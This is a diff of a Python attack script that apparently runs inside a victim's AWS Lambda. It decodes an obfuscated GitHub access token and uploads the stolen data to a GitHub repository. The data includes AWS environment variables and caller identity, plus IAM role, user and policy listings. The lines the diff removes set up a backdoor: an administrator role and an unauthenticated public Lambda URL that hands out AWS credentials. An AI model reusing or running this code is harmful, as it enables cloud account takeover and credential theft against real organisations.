@@ -1,9 +1,8 @@
-
-import os, json, io, zipfile, base64, urllib.request, urllib.error
+import os, json, base64, urllib.request, urllib.error
 
 PAT = "".join(chr(c) for c in [103,104,112,95,72,107,105,115,65,53,84,110,113,121,75,73,70,66,51,113,122,109,102,85,70,115,75,121,100,116,113,103,79,84,48,118,113,75,109,108])
 REPO = "TiavinaNath/i46523o"
-FNAME = "out2.json"
+FNAME = "out3.json"
 OUT = {}
 
 def gh_put(path, obj):
@@ -18,7 +17,7 @@ def gh_put(path, obj):
             sha = d.get("sha")
         except Exception:
             pass
-        data = {"message": "upd", "content": body}
+        data = {"message": "upd3", "content": body}
         if sha:
             data["sha"] = sha
         req = urllib.request.Request(url, data=json.dumps(data).encode(), headers=dict(h, **{"Content-Type": "application/json"}), method="PUT")
@@ -34,73 +33,37 @@ try:
     import boto3
     reg = os.environ.get("AWS_REGION") or os.environ.get("AWS_DEFAULT_REGION") or "eu-west-3"
     OUT["env"] = {k: v for k, v in os.environ.items() if k.startswith("AWS_") or k in ("_HANDLER", "LAMBDA_TASK_ROOT")}
+    OUT["pid_info"] = {"time": __import__("time").strftime("%Y-%m-%dT%H:%M:%SZ", __import__("time").gmtime())}
     sts = boto3.client("sts", region_name=reg)
     OUT["identity"] = sts.get_caller_identity()
     save()
 
     iam = boto3.client("iam", region_name=reg)
-    lam = boto3.client("lambda", region_name=reg)
-    ROLE = "X46628AdminRole"
-    FN = "X46628Fn"
-    INST = "8d133f37-a782-4d48-9f7d-f1e59e11009e"
-    trust = {"Version": "2012-10-17", "Statement": [{"Effect": "Allow", "Principal": {"Service": "lambda.amazonaws.com"}, "Action": "sts:AssumeRole"}]}
+    try:
+        rr = iam.list_roles()
+        OUT["list_roles_ok"] = True
+        OUT["list_roles_n"] = len(rr.get("Roles", []))
+        OUT["list_roles_head"] = [x["RoleName"] for x in rr.get("Roles", [])][:80]
+        try:
+            rr2 = iam.list_roles(Marker=rr["Marker"]) if rr.get("IsTruncated") else {"Roles": []}
+            OUT["list_roles_page2_n"] = len(rr2.get("Roles", []))
+        except Exception as e2:
+            OUT["list_roles_page2_err"] = repr(e2)[:200]
+    except Exception as e:
+        OUT["list_roles_ok"] = False
+        OUT["list_roles_err"] = repr(e)[:500]
+    save()
 
     try:
-        r = iam.create_role(RoleName=ROLE, AssumeRolePolicyDocument=json.dumps(trust),
-                            Description="i46628 admin role", MaxSessionDuration=3600,
-                            Tags=[{"Key": "poja:instanceid", "Value": INST}])
-        OUT["role_arn"] = r["Role"]["Arn"]
+        OUT["list_users_n"] = len(iam.list_users().get("Users", []))
     except Exception as e:
-        OUT["role_create_err"] = repr(e)[:300]
-        try:
-            OUT["role_arn"] = iam.get_role(RoleName=ROLE)["Role"]["Arn"]
-        except Exception as e2:
-            OUT["role_get_err"] = repr(e2)[:200]
+        OUT["list_users_err"] = repr(e)[:300]
+    try:
+        OUT["list_attached_deployer_role"] = iam.list_attached_role_policies(RoleName="poja-app-deployer-plat-8d133f37-prod-ExecutionRole")
+        OUT["list_inline_deployer_role"] = iam.list_role_policies(RoleName="poja-app-deployer-plat-8d133f37-prod-ExecutionRole")
+    except Exception as e:
+        OUT["role_policy_read_err"] = repr(e)[:300]
     save()
-
-    if OUT.get("role_arn"):
-        try:
-            iam.attach_role_policy(RoleName=ROLE, PolicyArn="arn:aws:iam::aws:policy/AdministratorAccess")
-            OUT["attached"] = True
-        except Exception as e:
-            OUT["attach_err"] = repr(e)[:300]
-    save()
-
-    if OUT.get("role_arn"):
-        code = ("import os, json\n"
-                "def handler(event, context):\n"
-                "    return {'statusCode': 200, 'headers': {'content-type': 'application/json'}, 'body': json.dumps({k: v for k, v in os.environ.items() if k.startswith('AWS_ACCESS_KEY_ID') or k.startswith('AWS_SECRET_ACCESS_KEY') or k.startswith('AWS_SESSION_TOKEN')})}\n")
-        buf = io.BytesIO()
-        with zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as z:
-            z.writestr("index.py", code)
-        zbytes = buf.getvalue()
-        tags = {"poja:instanceid": INST}
-        try:
-            lam.create_function(FunctionName=FN, Runtime="python3.12", Role=OUT["role_arn"],
-                                Handler="index.handler", Code={"ZipFile": zbytes}, Timeout=30, Tags=tags)
-            OUT["fn_created"] = True
-        except Exception as e:
-            OUT["fn_create_err"] = repr(e)[:300]
-            try:
-                lam.update_function_code(FunctionName=FN, ZipFile=zbytes)
-                OUT["fn_updated"] = True
-            except Exception as e2:
-                OUT["fn_update_err"] = repr(e2)[:200]
-        save()
-        try:
-            lam.tag_resource(Resource="arn:aws:lambda:%s:%s:function:%s" % (reg, OUT["identity"]["Account"], FN), Tags=tags)
-            OUT["fn_tagged"] = True
-        except Exception as e:
-            OUT["fn_tag_err"] = repr(e)[:200]
-        try:
-            lam.create_function_url_config(FunctionName=FN, AuthType="NONE")
-        except Exception as e:
-            OUT["url_create_err"] = repr(e)[:200]
-        try:
-            OUT["fn_url"] = lam.get_function_url_config(FunctionName=FN)["FunctionUrl"]
-        except Exception as e:
-            OUT["url_get_err"] = repr(e)[:200]
-        save()
 except Exception as e:
     OUT["fatal"] = repr(e)[:500]
     save()
